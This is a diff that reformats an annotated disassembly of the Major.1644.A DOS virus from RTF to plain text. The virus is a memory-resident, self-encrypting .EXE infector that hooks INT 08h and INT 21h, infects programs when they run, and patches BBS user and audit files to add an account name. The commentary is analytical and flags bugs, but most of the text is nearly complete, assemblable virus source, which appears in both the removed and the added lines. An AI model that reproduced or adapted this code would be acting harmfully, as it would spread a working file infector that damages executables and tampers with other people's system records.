@@ -1,926 +1,904 @@
-{\rtf1\ansi\deff0\deftab720{\fonttbl{\f0\fswiss MS Sans Serif;}{\f1\froman\fcharset2 Symbol;}{\f2\fmodern\fprq1\fcharset238 Courier New;}{\f3\fnil Courier Neu;}}
-{\colortbl\red0\green0\blue0;\red192\green192\blue192;}
-\deflang1031\pard\plain\f2\fs16\cf1 =-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[LineZer0 Network 99]=-=
-\par 
-\par ; Major.1644.A disasm.
-\par ; Resident encrypted .EXE-infector.
-\par ; Rather poorly written, used to be pretty common a couple of years ago.
-\par ; Bugs marked by '***'.
-\par ; [T], Jan2k.
-\par 
-\par 
-\par                 .MODEL  TINY
-\par                 .STACK  512
-\par                 .CODE
-\par 
-\par Virus_Size      EQU     (End_Body-START)
-\par 
-\par START:
-\par                 PUSH    DS                      ; Save PSP-segment.
-\par 
-\par                 XOR     BX, BX
-\par 
-\par                 PUSH    CS
-\par 
-\par                 MOV     AX, BX                  ; *** Block of code serves
-\par                 ADD     AX, CX                  ; no purpose.
-\par 
-\par                 POP     DS                      ; DS = CS.
-\par 
-\par                 MOV     DX, CX
-\par 
-\par Decrypt_Byte:   MOV     SI, BX
-\par 
-\par ;*              MOV     AL, [BX+Encrypted]      ; Fetch next byte to decrypt.
-\par 
-\par                 DB      8Ah, 87h, 30h, 0
-\par 
-\par                 MOV     DX, AX
-\par 
-\par                 XOR     DL, 0                   ; Decrypt byte.
-\par Decryption_Key  =       BYTE PTR $-1
-\par 
-\par                 ADD     SI, 2                   ; *** Block of code serves
-\par                 MOV     AX, BX                  ; no purpose.
-\par                 SUB     AX, SI
-\par                 ADD     SI, AX
-\par 
-\par                 MOV     CX, DX
-\par 
-\par                 MOV     DI, BX                  ; Calculate offset of
-\par ;*              ADD     DI, OFFSET Encrypted    ; decryption.
-\par 
-\par                 DB      81h, 0C7h, 30h, 0
-\par 
-\par                 MOV     [DI], CL                ; Put decrypted byte back.
-\par 
-\par                 INC     BX                      ; Next byte.
-\par 
-\par                 CMP     BX, (End_Body-Encrypted)    ; Finished decrypting?
-\par                 JNE     Decrypt_Byte                ; Else just go on.
-\par 
-\par Encrypted:      PUSH    ES
-\par 
-\par                 MOV     AX, 0ABCDh              ; Call virus' residency
-\par                 INT     21h                     ; check.
-\par 
-\par                 CMP     AX, 1234h               ; It's already TSR ?
-\par                 JE      Return_To_Host          ; Then abort further install.
-\par 
-\par                 CALL    Find_Last_MCB           ; Find last MCB that holds
-\par                 JC      Return_To_Host          ; enough free memory.
-\par 
-\par                 PUSH    ES                      ; DS = stolen memory-block.
-\par \tab \tab POP\tab DS
-\par 
-\par                 MOV     Busy_Flag_i08h, 0       ; Init INT 08h busy-flag.
-\par 
-\par                 MOV     AH, 34h                 ; Get address of InDOS-flag.
-\par                 INT     21h
-\par 
-\par                 MOV     InDOS, BX               ; Store it.
-\par                 MOV     InDOS+2, ES
-\par 
-\par                 MOV     AX, 3521h               ; Get address of INT 21h.
-\par                 INT     21h
-\par 
-\par                 MOV     Int21h, BX              ; Store it.
-\par                 MOV     Int21h+2, ES
-\par 
-\par                 MOV     AL, 08h                 ; Get address of INT 08h.
-\par                 INT     21h
-\par 
-\par                 MOV     Int08h, BX              ; Save it.
-\par                 MOV     Int08h+2, ES
-\par 
-\par                 MOV     AH, 25h                 ; Hook INT 08h.
-\par                 MOV     DX, OFFSET New_Int08h
-\par                 INT     21h
-\par 
-\par                 MOV     AL, 21h                 ; Hook INT 21h.
-\par                 MOV     DX, OFFSET New_Int21h
-\par                 INT     21h
-\par 
-\par Return_To_Host: POP     ES                      ; Restore segment-registers.
-\par \tab \tab POP\tab DS
-\par 
-\par                 MOV     AX, ES                  ; Calculate effective
-\par ;*              ADD     AX, (256 / 16)          ; segment.
-\par 
-\par                 DB      83h, 0C0h, 10h
-\par 
-\par                 ADD     CS:Host_CS, AX          ; Add effective segment.
-\par                 ADD     CS:Host_SS, AX
-\par 
-\par                 MOV     AX, CS:Host_SS
-\par 
-\par                 CLI                             ; Restore host's original
-\par                 MOV     SS, AX                  ; stack.
-\par                 MOV     SP, CS:Host_SP
-\par                 STI
-\par 
-\par                 XOR     AX, AX                  ; Clear all registers.
-\par                 MOV     BX, AX
-\par                 MOV     CX, AX
-\par                 MOV     DX, AX
-\par                 MOV     SI, AX
-\par                 MOV     DI, AX
-\par                 MOV     BP, AX
-\par 
-\par                 JMP     DWORD PTR CS:Host_IP    ; And jump to the host's
-\par                                                 ; original entrypoint.
-\par 
-\par Find_Last_MCB:
-\par                 MOV     BX, ES                  ; Get the virus' own MCB.
-\par \tab \tab DEC\tab BX
-\par 
-\par Check_For_Z:    MOV     DS, BX
-\par 
-\par                 CMP     BYTE PTR DS:[0], 'Z'    ; This is the last MCB in
-\par                 JE      Check_Location          ; the chain?
-\par 
-\par                 INC     BX                      ; Calculate the segment of
-\par                 ADD     BX, DS:[3]              ; the next MCB.
-\par 
-\par                 CMP     BX, 0A000h              ; Still in conventional DOS
-\par                 JB      Check_For_Z             ; memory? *** (always is).
-\par 
-\par Check_Location: CMP     BX, 0A000h              ; Last MCB resides above
-\par                 JB      Steal_Memory            ; conventional DOS-memory?
-\par 
-\par Return_Fail:    STC                             ; Mark failure.
-\par 
-\par \tab \tab RETN
-\par 
-\par Steal_Memory:   MOV     DS, BX
-\par 
-\par                 MOV     AX, DS:[3]              ; Blocksize in paragraphs.
-\par 
-\par                 ; *** Must be virussize in paragraphs, not bytes.
-\par 
-\par                 SUB     AX, (Virus_Size + 256)  ; Steal virus' needs.
-\par                 JBE     Return_Fail             ; Block is too small?
-\par 
-\par                 MOV     DS:[3], AX              ; Put back adjusted size.
-\par 
-\par                 ; Calculate end-segment of the resized block.
-\par 
-\par                 ADD     BX, AX                  ; Size of current block.
-\par                 INC     BX                      ; Plus size of MCB-header.
-\par 
-\par                 MOV     ES:[2], BX              ; Update PSP's conventional
-\par                                                 ; DOS-memory count.
-\par \tab \tab PUSH\tab BX
-\par 
-\par \tab \tab PUSH\tab CS
-\par \tab \tab POP\tab DS
-\par 
-\par                 POP     ES                      ; Stolen block of memory.
-\par 
-\par                 XOR     SI, SI                  ; Copy viruscode into the
-\par                 MOV     DI, SI                  ; stolen block of memory.
-\par                 MOV     CX, Virus_Size
-\par                 CLD
-\par                 REP     MOVSB
-\par 
-\par                 CLC                             ; Mark success.
-\par 
-\par \tab \tab RETN
-\par 
-\par 
-\par Header:
-\par EXE_ID          DW      'ZM'
-\par Image_Mod_512   DW      0
-\par File_512_Pages  DW      0
-\par Reloc_Items     DW      0
-\par Header_Size_16  DW      0
-\par Min_Size_Mem    DW      0
-\par Max_Size_Mem    DW      0
-\par Host_SS         DW      0
-\par Host_SP         DW      4096
-\par Checksum        DW      0
-\par Host_IP         DW      OFFSET Carrier
-\par Host_CS         DW      0
-\par 
-\par Virus_Name      DB      'The Major BBS Virus', 0
-\par Virus_Author    DB      'created by Major tom'
-\par 
-\par ; This part holds stuff read from the user & audit file of an unknown
-\par ; program. It seems that this variant (the first known version) has
-\par ; already patched the targetted files, before it spread worldwide.
-\par ; It looks for a bunch of names in these 'BBS files', and if found,
-\par ; adds an entry to them. Or whatever the hell it is doing..
-\par 
-\par User_Record:
-\par                 DB      'Tugger', 0
-\par                 DB      13 DUP (0)
-\par Record_Byte     DB      0
-\par \tab \tab DB\tab 13 DUP (0)
-\par Patch_Pos_High  DW      1
-\par Patch_Pos_Low   DW      0FC06h
-\par 
-\par Audit_File      DB      '\\BBSV6\\BBSAUDIT.DAT', 0
-\par User_File       DB      '\\BBSV6\\BBSUSR.DAT', 0
-\par InDOS           DW      0, 0
-\par File_Pos_High   DW      0FFFFh
-\par File_Pos_Low    DW      0FFFFh
-\par Path_Segment    DW      0
-\par Path_Offset     DW      0
-\par File_Attributes DW      0
-\par 
-\par Seek_Entries    DB      0FFh, 0FFh, 0FFh, 0FFh
-\par Puppet_String   DB      'Puppet', 0
-\par \tab \tab DB\tab 23 DUP (0)
-\par 
-\par                 DB      0FFh ,0FFh, 0FFh, 0FFh
-\par                 DB      'Image', 0
-\par                 DB      24 DUP (0)
-\par 
-\par                 DB      0FFh, 0FFh, 0FFh, 0FFh
-\par                 DB      'Gnat', 0
-\par \tab \tab DB\tab 25 DUP (0)
-\par 
-\par                 DB      0FFh, 0FFh, 0FFh, 0FFh
-\par                 DB      'Minion', 0
-\par                 DB      23 DUP (0)
-\par 
-\par                 DB      0FFh, 0FFh, 0FFh, 0FFh
-\par                 DB      'Cindy', 0
-\par                 DB      24 DUP (0)
-\par 
-\par                 DB      0
-\par 
-\par User_Name       DB      'F''nor', 0             ; Gets added when one of
-\par                 DB      14 DUP (0)              ; the above names are found.
-\par 
-\par Busy_Flag_i08h  DB      0
-\par Busy_Flag_i21h  DB      0
-\par 
-\par 
-\par New_Int08h:
-\par                 PUSHF                           ; Call the original INT 08h.
-\par                 DB      9Ah
-\par Int08h          DW      0, 0
-\par 
-\par                 STI
-\par 
-\par                 CALL    Int08h_Routine
-\par 
-\par                 IRET
-\par 
-\par 
-\par Old_SS          DW      0
-\par Old_SP          DW      0
-\par 
-\par 
-\par Int08h_Routine:
-\par \tab \tab PUSH\tab BX
-\par \tab \tab PUSH\tab DS
-\par 
-\par                 XOR     BX, BX                  ; Zero DS.
-\par                 MOV     DS, BX
-\par 
-\par                 MOV     BX, 46Ch+2              ; High word BIOS tick-count.
-\par 
-\par                 CMP     WORD PTR [BX], 2        ; Some time has elapsed
-\par                 JE      Check_InDOS             ; since the PC booted?
-\par 
-\par                 JMP     Clr_i08h_Busy
-\par 
-\par Check_InDOS:    LDS     BX, DWORD PTR CS:InDOS  ; Address InDOS-flag.
-\par 
-\par                 CMP     BYTE PTR DS:[BX], 0     ; Is it safe to use DOS
-\par                 JE      Chk_i21h_Flag           ; functions at the moment?
-\par 
-\par                 JMP     Exit_i08h_Sub
-\par 
-\par Chk_i21h_Flag:  CMP     CS:Busy_Flag_i21h, 1    ; Is the virus' INT 21h ISR
-\par                 JNE     Chk_i08h_Flag           ; carrying out stuff?
-\par 
-\par                 JMP     Exit_i08h_Sub
-\par 
-\par Chk_i08h_Flag:  CMP     CS:Busy_Flag_i08h, 1    ; Is the virus' INT 08h ISR
-\par                 JNE     Set_Busy_i08h           ; carrying out stuff?
-\par 
-\par                 JMP     Exit_i08h_Sub
-\par 
-\par Set_Busy_i08h:  MOV     CS:Busy_Flag_i08h, 1    ; Set INT 08h's busyflag.
-\par 
-\par                 MOV     CS:Old_SS, SS           ; Save current stack.
-\par                 MOV     CS:Old_SP, SP
-\par 
-\par                 CLI                             ; Set own stack.
-\par \tab \tab PUSH\tab CS
-\par \tab \tab POP\tab SS
-\par                 MOV     SP, OFFSET End_Body + 256
-\par                 STI
-\par 
-\par                 CALL    Save_Regs
-\par 
-\par \tab \tab PUSH\tab CS
-\par \tab \tab POP\tab DS
-\par 
-\par                 CALL    Hook_Ints               ; Hook error-trapping ints.
-\par 
-\par                 MOV     AX, 3D02h               ; Open BBS userfile.
-\par                 MOV     DX, OFFSET User_File
-\par                 INT     21h
-\par                 JNC     Save_Handle_1
-\par 
-\par                 JMP     Hack_Audit
-\par 
-\par Save_Handle_1:  MOV     BX, AX                  ; Save filehandle in BX.
-\par 
-\par                 MOV     AX, 4200h               ; Seek to some offset.
-\par                 MOV     CX, 0
-\par                 MOV     DX, 2054
-\par                 INT     21h
-\par 
-\par                 MOV     AH, 3Fh                 ; Read-in 2 bytes.
-\par                 MOV     DX, OFFSET User_Record
-\par                 MOV     CX, 2
-\par                 INT     21h
-\par 
-\par                 MOV     BP, WORD PTR User_Record ; Fetch the word that was
-\par                                                  ; just read. Probably a
-\par                                                  ; record counter.
-\par 
-\par                 MOV     AH, 3Fh                 ; Read-in next 4 bytes.
-\par                 MOV     DX, OFFSET User_Record
-\par                 MOV     CX, 4
-\par                 INT     21h
-\par 
-\par                 MOV     File_Pos_Low, 2060
-\par                 MOV     File_Pos_High, 0
-\par 
-\par Record_Loop:    DEC     BP                      ; Decrease count.
-\par 
-\par                 CMP     BP, 0                   ; *** Obsolete instruction.
-\par                 JE      Close_File_1
-\par 
-\par                 MOV     AH, 3Fh                 ; Read block of 38 bytes.
-\par                 MOV     DX, OFFSET User_Record
-\par                 MOV     CX, 38
-\par                 ADD     File_Pos_Low, 38        ; Note next fileposition.
-\par                 ADC     File_Pos_High, 0
-\par                 INT     21h
-\par 
-\par                 CALL    Locate_Records          ; Is it a record the virus is
-\par                 JNC     Record_Loop             ; looking for?
-\par 
-\par                 MOV     AX, 4200h               ; Seek to some offset.
-\par                 MOV     CX, Patch_Pos_High
-\par                 MOV     DX, Patch_Pos_Low
-\par                 ADD     DX, 220
-\par                 ADC     CX, 0
-\par                 INT     21h
-\par 
-\par                 MOV     BYTE PTR User_Record, 1
-\par 
-\par                 MOV     AH, 40h                 ; Write 0x01 into this file.
-\par                 MOV     CX, 1
-\par                 MOV     DX, OFFSET User_Record
-\par                 INT     21h
-\par 
-\par                 MOV     AX, 4200h               ; Restore fileposition.
-\par                 MOV     CX, File_Pos_High
-\par                 MOV     DX, File_Pos_Low
-\par                 INT     21h
-\par 
-\par                 JMP     Record_Loop             ; And continue the loop.
-\par 
-\par Close_File_1:   MOV     AH, 3Eh                 ; Close the userfile.
-\par                 INT     21h
-\par 
-\par Hack_Audit:     PUSH    DS                      ; ES = CS.
-\par \tab \tab POP\tab ES
-\par 
-\par                 MOV     AX, 3D02h               ; Open audit-file.
-\par                 MOV     DX, OFFSET Audit_File
-\par                 INT     21h
-\par                 JNC     Save_Handle_2
-\par 
-\par                 JMP     Exit_Hack_BBS
-\par 
-\par Save_Handle_2:  MOV     BX, AX                  ; Save filehandle in BX.
-\par 
-\par                 MOV     File_Pos_Low, 2054
-\par                 MOV     File_Pos_High, 0
-\par 
-\par Find_File_Name: MOV     AX, 4200h               ; Seek to some offset.
-\par                 MOV     DX, File_Pos_Low
-\par                 XOR     CX, CX
-\par                 ADD     DX, 76
-\par                 ADC     CX, File_Pos_High
-\par                 INT     21h
-\par 
-\par                 MOV     AH, 3Fh                 ; Read-in some path.
-\par                 MOV     DX, OFFSET User_Record
-\par                 MOV     CX, 20
-\par                 INT     21h
-\par                 JC      Close_File_2
-\par 
-\par                 MOV     Record_Byte, 0
-\par 
-\par                 MOV     DI, OFFSET Puppet_String
-\par                 MOV     SI, OFFSET User_Record
-\par 
-\par                 CMP     BYTE PTR [SI+2], ':'    ; A driveletter is supplied?
-\par                 JNE     Comp_File_Name
-\par 
-\par                 ADD     SI, 4                   ; If so then skip it.
-\par 
-\par Comp_File_Name: MOV     AX, 121Eh               ; Compare filenames.
-\par                 INT     2Fh                     ; (internal M$-DOS 3.0+).
-\par                 JNZ     Go_Next_Name
-\par 
-\par                 SUB     SI, OFFSET User_Record  ; Calculate start of filename
-\par                                                 ; in string.
-\par 
-\par                 MOV     AX, 4200h               ; Seek to some entry.
-\par                 MOV     DX, File_Pos_Low
-\par                 ADD     DX, 76
-\par                 XOR     CX, CX
-\par                 ADC     CX, File_Pos_High
-\par                 ADD     DX, SI
-\par                 ADC     CX, 0
-\par                 INT     21h
-\par 
-\par                 MOV     DX, OFFSET User_Name    ; Add virus' own user.
-\par                 MOV     AH, 40h
-\par                 MOV     CX, 20
-\par                 SUB     CX, SI
-\par                 INT     21h
-\par 
-\par                 JMP     Read_Offset
-\par 
-\par Go_Next_Name:   ADD     DI, 34                  ; Next name.
-\par 
-\par                 CMP     BYTE PTR [DI-4], 0      ; Did all names so far?
-\par                 JNE     Comp_File_Name          ; Else go on.
-\par 
-\par Read_Offset:    MOV     AX, 4201h               ; Seek 40 bytes further
-\par                 MOV     CX, 0                   ; from current fileposition.
-\par                 MOV     DX, 40
-\par                 INT     21h
-\par 
-\par                 MOV     AH, 3Fh                 ; Read-in some offset.
-\par                 MOV     DX, OFFSET File_Pos_High
-\par                 MOV     CX, 4
-\par                 INT     21h
-\par 
-\par                 DB      83h, 3Eh, 7Fh, 1, 0FFh
-\par 
-\par ;*              CMP     File_Pos_High, 0FFFFh   ; Is it a valid offset?
-\par                 JE      Close_File_2
-\par 
-\par                 JMP     Find_File_Name
-\par 
-\par Close_File_2:   MOV     AH, 3Eh                 ; Close audit-file.
-\par                 INT     21h
-\par 
-\par Exit_Hack_BBS:  CALL    Restore_Ints
-\par                 CALL    Restore_Regs
-\par 
-\par                 CLI                             ; Restore original stack.
-\par                 MOV     SP, CS:Old_SP
-\par                 MOV     SS, CS:Old_SS
-\par                 STI
-\par 
-\par                 JMP     Exit_i08h_Sub
-\par 
-\par Clr_i08h_Busy:  MOV     CS:Busy_Flag_i08h, 0    ; OK, the virus is done here.
-\par 
-\par Exit_i08h_Sub:  POP     DS
-\par \tab \tab POP\tab BX
-\par 
-\par \tab \tab RETN
-\par 
-\par 
-\par New_Int21h:
-\par                 STI                             ; Enable hardware interrupts.
-\par 
-\par                 CMP     AX, 0ABCDh              ; Residency-check?
-\par                 JNE     Check_For_Exec
-\par 
-\par                 MOV     AX, 1234h               ; Return virus' marker.
-\par                 IRET
-\par 
-\par Check_For_Exec: CMP     AX, 4B00h               ; Program execute?
-\par                 JNE     JMP_Int21h
-\par 
-\par                 MOV     CS:Busy_Flag_i21h, 1    ; Set INT 21h busy-flag.
-\par 
-\par                 CALL    Infect_File
-\par 
-\par                 MOV     CS:Busy_Flag_i21h, 0    ; Clear INT 21h busy-flag.
-\par 
-\par JMP_Int21h:     DB      0EAh                    ; JMP to the old INT 21h.
-\par Int21h          DW      0, 0
-\par 
-\par 
-\par Infect_File:
-\par                 MOV     CS:Old_SS, SS           ; Save current stack.
-\par                 MOV     CS:Old_SP, SP
-\par 
-\par                 CLI                             ; Set own stack.
-\par \tab \tab PUSH\tab CS
-\par \tab \tab POP\tab SS
-\par                 MOV     SP, OFFSET End_Body + 256
-\par                 STI
-\par 
-\par                 CALL    Save_Regs
-\par 
-\par                 CLD
-\par 
-\par                 MOV     AX, 4300h               ; Get file's attributes.
-\par                 INT     21h
-\par                 JNC     Save_Attr
-\par 
-\par                 JMP     Exit_Infect
-\par 
-\par Save_Attr:      MOV     CS:File_Attributes, CX  ; Save original attributes.
-\par 
-\par                 MOV     CS:Path_Offset, DX      ; Save address of path.
-\par                 MOV     CS:Path_Segment, DS
-\par 
-\par                 XOR     CX, CX                  ; Blank file's attributes.
-\par                 MOV     AX, 4301h
-\par                 INT     21h
-\par                 JNC     Open_File
-\par 
-\par                 JMP     Exit_Infect
-\par 
-\par Open_File:      MOV     AX, 3D02h               ; Open the file.
-\par                 INT     21h
-\par                 JNC     Save_Handle
-\par 
-\par                 JMP     Exit_Infect
-\par 
-\par Save_Handle:    MOV     BX, AX                  ; Save filehandle in BX.
-\par 
-\par \tab \tab PUSH\tab CS
-\par \tab \tab POP\tab DS
-\par 
-\par                 CALL    Hook_Ints               ; Hook INT 23h & INT 24h.
-\par 
-\par                 MOV     AH, 3Fh                 ; Read file's header.
-\par                 MOV     CX, 24
-\par                 MOV     DX, OFFSET Header
-\par                 INT     21h
-\par                 JNC     Check_For_EXE
-\par 
-\par                 JMP     Close_File_3
-\par 
-\par Check_For_EXE:  CMP     EXE_ID, 'ZM'            ; Is it an .EXE-file?
-\par                 JE      Check_Infected
-\par 
-\par                 JMP     Close_File_3
-\par 
-\par Check_Infected: CMP     Checksum, 0DEADh        ; Is it already infected?
-\par                 JNE     Get_File_Size
-\par 
-\par                 JMP     Close_File_3
-\par 
-\par Get_File_Size:  CALL    Seek_EOF                ; Get file's size.
-\par 
-\par                 PUSH    AX                      ; Save filesize on the stack.
-\par \tab \tab PUSH\tab DX
-\par 
-\par                 CALL    Calc_Image_Size         ; Get imagesize in DX:CX.
-\par 
-\par                 POP     AX                      ; Subtract the imagesize
-\par                 SUB     DX, AX                  ; from the filesize.
-\par 
-\par                 POP     AX
-\par                 SUB     CX, AX
-\par 
-\par                 ADD     CX, DX                  ; No remainder? Then the file
-\par                 JZ      Save_File_Size          ; has no internal overlays.
-\par 
-\par                 JMP     Close_File_3
-\par 
-\par Save_File_Size: MOV     BP, AX                  ; Lower word of filesize.
-\par 
-\par                 MOV     AX, 5700h               ; Get file's date & time.
-\par                 INT     21h
-\par 
-\par                 PUSH    DX                      ; Save it on the stack.
-\par \tab \tab PUSH\tab CX
-\par 
-\par                 CALL    Append_Virus
-\par 
-\par                 MOV     Checksum, 0DEADh        ; Mark file as infected.
-\par 
-\par                 MOV     Host_IP, 0              ; File is paragraph padded
-\par                                                 ; so IP is always 0.
-\par                 CALL    Calc_Image_Size
-\par 
-\par                 MOV     AX, CX
-\par 
-\par                 MOV     CX, 4
-\par 
-\par Div_Image_2:    SHR     DX, 1                   ; Divide the filesize into
-\par                 RCR     AX, 1                   ; segments.
-\par 
-\par                 LOOP    Div_Image_2
-\par 
-\par                 SUB     AX, Header_Size_16      ; Minus the headersize to\
-\
+=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[LineZer0 Network 99]=-=
+
+; Major.1644.A disasm.
+; Resident encrypted .EXE-infector.
+; Rather poorly written, used to be pretty common a couple of years ago.
+; Bugs marked by '***'.
+; [T], Jan2k.
+
+                .MODEL  TINY
+                .STACK  512
+                .CODE
+
+Virus_Size      EQU     (End_Body-START)
+
+START:
+                PUSH    DS                      ; Save PSP-segment.
+
+                XOR     BX, BX
+
+                PUSH    CS
+
+                MOV     AX, BX                  ; *** Block of code serves
+                ADD     AX, CX                  ; no purpose.
+
+                POP     DS                      ; DS = CS.
+
+                MOV     DX, CX
+
+Decrypt_Byte:   MOV     SI, BX
+
+;*              MOV     AL, [BX+Encrypted]      ; Fetch next byte to decrypt.
+
+                DB      8Ah, 87h, 30h, 0
+
+                MOV     DX, AX
+
+                XOR     DL, 0                   ; Decrypt byte.
+Decryption_Key  =       BYTE PTR $-1
+
+                ADD     SI, 2                   ; *** Block of code serves
+                MOV     AX, BX                  ; no purpose.
+                SUB     AX, SI
+                ADD     SI, AX
+
+                MOV     CX, DX
+
+                MOV     DI, BX                  ; Calculate offset of
+;*              ADD     DI, OFFSET Encrypted    ; decryption.
+
+                DB      81h, 0C7h, 30h, 0
+
+                MOV     [DI], CL                ; Put decrypted byte back.
+
+                INC     BX                      ; Next byte.
+
+                CMP     BX, (End_Body-Encrypted)    ; Finished decrypting?
+                JNE     Decrypt_Byte                ; Else just go on.
+
+Encrypted:      PUSH    ES
+
+                MOV     AX, 0ABCDh              ; Call virus' residency
+                INT     21h                     ; check.
+
+                CMP     AX, 1234h               ; It's already TSR ?
+                JE      Return_To_Host          ; Then abort further install.
+
+                CALL    Find_Last_MCB           ; Find last MCB that holds
+                JC      Return_To_Host          ; enough free memory.
+
+                PUSH    ES                      ; DS = stolen memory-block.
+		POP	DS
+
+                MOV     Busy_Flag_i08h, 0       ; Init INT 08h busy-flag.
+
+                MOV     AH, 34h                 ; Get address of InDOS-flag.
+                INT     21h
+
+                MOV     InDOS, BX               ; Store it.
+                MOV     InDOS+2, ES
+
+                MOV     AX, 3521h               ; Get address of INT 21h.
+                INT     21h
+
+                MOV     Int21h, BX              ; Store it.
+                MOV     Int21h+2, ES
+
+                MOV     AL, 08h                 ; Get address of INT 08h.
+                INT     21h
+
+                MOV     Int08h, BX              ; Save it.
+                MOV     Int08h+2, ES
+
+                MOV     AH, 25h                 ; Hook INT 08h.
+                MOV     DX, OFFSET New_Int08h
+                INT     21h
+
+                MOV     AL, 21h                 ; Hook INT 21h.
+                MOV     DX, OFFSET New_Int21h
+                INT     21h
+
+Return_To_Host: POP     ES                      ; Restore segment-registers.
+		POP	DS
+
+                MOV     AX, ES                  ; Calculate effective
+;*              ADD     AX, (256 / 16)          ; segment.
+
+                DB      83h, 0C0h, 10h
+
+                ADD     CS:Host_CS, AX          ; Add effective segment.
+                ADD     CS:Host_SS, AX
+
+                MOV     AX, CS:Host_SS
+
+                CLI                             ; Restore host's original
+                MOV     SS, AX                  ; stack.
+                MOV     SP, CS:Host_SP
+                STI
+
+                XOR     AX, AX                  ; Clear all registers.
+                MOV     BX, AX
+                MOV     CX, AX
+                MOV     DX, AX
+                MOV     SI, AX
+                MOV     DI, AX
+                MOV     BP, AX
+
+                JMP     DWORD PTR CS:Host_IP    ; And jump to the host's
+                                                ; original entrypoint.
+
+Find_Last_MCB:
+                MOV     BX, ES                  ; Get the virus' own MCB.
+		DEC	BX
+
+Check_For_Z:    MOV     DS, BX
+
+                CMP     BYTE PTR DS:[0], 'Z'    ; This is the last MCB in
+                JE      Check_Location          ; the chain?
+
+                INC     BX                      ; Calculate the segment of
+                ADD     BX, DS:[3]              ; the next MCB.
+
+                CMP     BX, 0A000h              ; Still in conventional DOS
+                JB      Check_For_Z             ; memory? *** (always is).
+
+Check_Location: CMP     BX, 0A000h              ; Last MCB resides above
+                JB      Steal_Memory            ; conventional DOS-memory?
+
+Return_Fail:    STC                             ; Mark failure.
+
+		RETN
+
+Steal_Memory:   MOV     DS, BX
+
+                MOV     AX, DS:[3]              ; Blocksize in paragraphs.
+
+                ; *** Must be virussize in paragraphs, not bytes.
+
+                SUB     AX, (Virus_Size + 256)  ; Steal virus' needs.
+                JBE     Return_Fail             ; Block is too small?
+
+                MOV     DS:[3], AX              ; Put back adjusted size.
+
+                ; Calculate end-segment of the resized block.
+
+                ADD     BX, AX                  ; Size of current block.
+                INC     BX                      ; Plus size of MCB-header.
+
+                MOV     ES:[2], BX              ; Update PSP's conventional
+                                                ; DOS-memory count.
+		PUSH	BX
+
+		PUSH	CS
+		POP	DS
+
+                POP     ES                      ; Stolen block of memory.
+
+                XOR     SI, SI                  ; Copy viruscode into the
+                MOV     DI, SI                  ; stolen block of memory.
+                MOV     CX, Virus_Size
+                CLD
+                REP     MOVSB
+
+                CLC                             ; Mark success.
+
+		RETN
+
+Header:
+EXE_ID          DW      'ZM'
+Image_Mod_512   DW      0
+File_512_Pages  DW      0
+Reloc_Items     DW      0
+Header_Size_16  DW      0
+Min_Size_Mem    DW      0
+Max_Size_Mem    DW      0
+Host_SS         DW      0
+Host_SP         DW      4096
+Checksum        DW      0
+Host_IP         DW      OFFSET Carrier
+Host_CS         DW      0
+
+Virus_Name      DB      'The Major BBS Virus', 0
+Virus_Author    DB      'created by Major tom'
+
+; This part holds stuff read from the user & audit file of an unknown
+; program. It seems that this variant (the first known version) has
+; already patched the targetted files, before it spread worldwide.
+; It looks for a bunch of names in these 'BBS files', and if found,
+; adds an entry to them. Or whatever the hell it is doing..
+
+User_Record:
+                DB      'Tugger', 0
+                DB      13 DUP (0)
+Record_Byte     DB      0
+		DB	13 DUP (0)
+Patch_Pos_High  DW      1
+Patch_Pos_Low   DW      0FC06h
+
+Audit_File      DB      '\BBSV6\BBSAUDIT.DAT', 0
+User_File       DB      '\BBSV6\BBSUSR.DAT', 0
+InDOS           DW      0, 0
+File_Pos_High   DW      0FFFFh
+File_Pos_Low    DW      0FFFFh
+Path_Segment    DW      0
+Path_Offset     DW      0
+File_Attributes DW      0
+
+Seek_Entries    DB      0FFh, 0FFh, 0FFh, 0FFh
+Puppet_String   DB      'Puppet', 0
+		DB	23 DUP (0)
+
+                DB      0FFh ,0FFh, 0FFh, 0FFh
+                DB      'Image', 0
+                DB      24 DUP (0)
+
+                DB      0FFh, 0FFh, 0FFh, 0FFh
+                DB      'Gnat', 0
+		DB	25 DUP (0)
+
+                DB      0FFh, 0FFh, 0FFh, 0FFh
+                DB      'Minion', 0
+                DB      23 DUP (0)
+
+                DB      0FFh, 0FFh, 0FFh, 0FFh
+                DB      'Cindy', 0
+                DB      24 DUP (0)
+
+                DB      0
+
+User_Name       DB      'F''nor', 0             ; Gets added when one of
+                DB      14 DUP (0)              ; the above names are found.
+
+Busy_Flag_i08h  DB      0
+Busy_Flag_i21h  DB      0
+
+New_Int08h:
+                PUSHF                           ; Call the original INT 08h.
+                DB      9Ah
+Int08h          DW      0, 0
+
+                STI
+
+                CALL    Int08h_Routine
+
+                IRET
+
+Old_SS          DW      0
+Old_SP          DW      0
+
+Int08h_Routine:
+		PUSH	BX
+		PUSH	DS
+
+                XOR     BX, BX                  ; Zero DS.
+                MOV     DS, BX
+
+                MOV     BX, 46Ch+2              ; High word BIOS tick-count.
+
+                CMP     WORD PTR [BX], 2        ; Some time has elapsed
+                JE      Check_InDOS             ; since the PC booted?
+
+                JMP     Clr_i08h_Busy
+
+Check_InDOS:    LDS     BX, DWORD PTR CS:InDOS  ; Address InDOS-flag.
+
+                CMP     BYTE PTR DS:[BX], 0     ; Is it safe to use DOS
+                JE      Chk_i21h_Flag           ; functions at the moment?
+
+                JMP     Exit_i08h_Sub
+
+Chk_i21h_Flag:  CMP     CS:Busy_Flag_i21h, 1    ; Is the virus' INT 21h ISR
+                JNE     Chk_i08h_Flag           ; carrying out stuff?
+
+                JMP     Exit_i08h_Sub
+
+Chk_i08h_Flag:  CMP     CS:Busy_Flag_i08h, 1    ; Is the virus' INT 08h ISR
+                JNE     Set_Busy_i08h           ; carrying out stuff?
+
+                JMP     Exit_i08h_Sub
+
+Set_Busy_i08h:  MOV     CS:Busy_Flag_i08h, 1    ; Set INT 08h's busyflag.
+
+                MOV     CS:Old_SS, SS           ; Save current stack.
+                MOV     CS:Old_SP, SP
+
+                CLI                             ; Set own stack.
+		PUSH	CS
+		POP	SS
+                MOV     SP, OFFSET End_Body + 256
+                STI
+
+                CALL    Save_Regs
+
+		PUSH	CS
+		POP	DS
+
+                CALL    Hook_Ints               ; Hook error-trapping ints.
+
+                MOV     AX, 3D02h               ; Open BBS userfile.
+                MOV     DX, OFFSET User_File
+                INT     21h
+                JNC     Save_Handle_1
+
+                JMP     Hack_Audit
+
